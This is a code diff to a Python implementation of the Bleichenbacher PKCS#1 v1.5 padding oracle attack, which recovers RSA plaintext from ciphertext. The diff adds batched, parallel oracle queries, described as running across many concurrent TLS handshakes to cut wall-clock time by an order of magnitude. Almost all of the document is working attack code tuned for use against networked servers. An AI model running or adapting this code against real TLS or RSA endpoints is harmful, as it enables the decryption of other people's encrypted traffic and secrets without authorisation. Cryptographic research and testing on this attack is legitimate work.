@@ -23,11 +23,19 @@ The four steps below correspond to §3 of the paper:
     Step 3 (narrow M) — replace each old interval with the conforming
                               sub-intervals reachable through s.
     Step 4 (terminate) — when M = {[a, a]}, return a.
+
+The linear-search inner loops in step 1, 2a, 2b, and 2c each call the
+oracle in a tight serial loop. When the oracle exposes a `batch`
+method, those loops batch through it instead so the network
+round-trips parallelise across many concurrent TLS handshakes; this
+typically cuts wall-clock time by an order of magnitude. A purely
+synthetic oracle without a `batch` method falls through to the
+serial path automatically.
 """
 
 from __future__ import annotations
 
-from typing import Callable, List, Tuple
+from typing import Callable, List, Optional, Tuple
 
 Interval = Tuple[int, int]
 Oracle = Callable[[int], bool]
@@ -39,6 +47,8 @@ def attack(
     e: int,
     oracle: Oracle,
     progress: Callable[[int, int, int], None] | None = None,
+    forward_batch: int = 64,
+    range_batch: int = 256,
 ) -> int:
     """Recover plaintext m from ciphertext c using a PKCS#1 v1.5 padding oracle.
 
@@ -47,7 +57,11 @@ def attack(
         n:       RSA modulus.
         e:       RSA public exponent.
         oracle:  callable c' -> True iff (c'^d mod n) starts with 0x00 0x02.
+                 If the oracle exposes `batch(list_of_c) -> list_of_bool`,
+                 the algorithm uses it for parallel linear scans.
         progress: optional callback(iteration, num_intervals, log2_remaining).
+        forward_batch: batch size for unbounded forward scans (steps 1, 2a, 2b).
+        range_batch:   batch size for the bounded scan in step 2c.
 
     Returns:
         The recovered plaintext m as an integer (0 <= m < n).
@@ -64,9 +78,7 @@ def attack(
         s0 = 1
         c0 = c
     else:
-        s0 = 2
-        while not oracle((c * pow(s0, e, n)) % n):
-            s0 += 1
+        s0 = _scan_forward(oracle, c, e, n, s_start=2, batch_size=forward_batch)
         c0 = (c * pow(s0, e, n)) % n
 
     intervals: List[Interval] = [(big_b2, big_b3 - 1)]
@@ -78,28 +90,20 @@ def attack(
 
         if iteration == 1 or len(intervals) > 1:
             # Step 2a (first iteration) or Step 2b: linear search from s upward.
-            if iteration == 1:
-                s_candidate = s
-            else:
-                s_candidate = s + 1
-            while not oracle((c0 * pow(s_candidate, e, n)) % n):
-                s_candidate += 1
-            s = s_candidate
+            s_start = s if iteration == 1 else s + 1
+            s = _scan_forward(oracle, c0, e, n, s_start, batch_size=forward_batch)
         else:
             # Step 2c: single-interval search using r and the bound on s.
             a, b = intervals[0]
             r = (2 * (b * s - big_b2) + n - 1) // n  # ceil(2(bs - 2B) / n)
-            found = False
-            while not found:
+            found = None
+            while found is None:
                 s_lo = (big_b2 + r * n + b - 1) // b  # ceil((2B + rn) / b)
                 s_hi = (big_b3 + r * n) // a          # floor((3B + rn) / a)
-                for s_candidate in range(s_lo, s_hi + 1):
-                    if oracle((c0 * pow(s_candidate, e, n)) % n):
-                        s = s_candidate
-                        found = True
-                        break
-                if not found:
+                found = _scan_range(oracle, c0, e, n, s_lo, s_hi, batch_size=range_batch)
+                if found is None:
                     r += 1
+            s = found
 
         # Step 3: narrow each interval using s.
         new_intervals: List[Interval] = []
@@ -125,6 +129,68 @@ def attack(
         if len(intervals) == 1 and intervals[0][0] == intervals[0][1]:
             m_blinded = intervals[0][0]
             return (m_blinded * pow(s0, -1, n)) % n
+
+
+def _scan_forward(
+    oracle: Oracle,
+    c0: int,
+    e: int,
+    n: int,
+    s_start: int,
+    batch_size: int = 64,
+) -> int:
+    """Smallest s >= s_start such that oracle((c0 * s^e) mod n) is True.
+
+    Falls back to a serial loop when the oracle has no `batch` method,
+    so synthetic in-process oracles still work without modification.
+    """
+    batch_fn = getattr(oracle, "batch", None)
+    if not callable(batch_fn) or batch_size <= 1:
+        s = s_start
+        while not oracle((c0 * pow(s, e, n)) % n):
+            s += 1
+        return s
+
+    s = s_start
+    while True:
+        cs = [(c0 * pow(s + i, e, n)) % n for i in range(batch_size)]
+        results = batch_fn(cs)
+        for i, r in enumerate(results):
+            if r:
+                return s + i
+        s += batch_size
+
+
+def _scan_range(
+    oracle: Oracle,
+    c0: int,
+    e: int,
+    n: int,
+    s_lo: int,
+    s_hi: int,
+    batch_size: int = 256,
+) -> Optional[int]:
+    """Smallest s in [s_lo, s_hi] with oracle conforming, or None if no s qualifies."""
+    if s_lo > s_hi:
+        return None
+
+    batch_fn = getattr(oracle, "batch", None)
+    if not callable(batch_fn) or batch_size <= 1:
+        for s in range(s_lo, s_hi + 1):
+            if oracle((c0 * pow(s, e, n)) % n):
+                return s
+        return None
+
+    s = s_lo
+    while s <= s_hi:
+        upper = min(s + batch_size, s_hi + 1)
+        cs = [(c0 * pow(sx, e, n)) % n for sx in range(s, upper)]
+        results = batch_fn(cs)
+        for i, r in enumerate(results):
+            if r:
+                return s + i
+        s = upper
+    return None
 
 
 def _merge_interval(intervals: List[Interval], new: Interval) -> None:
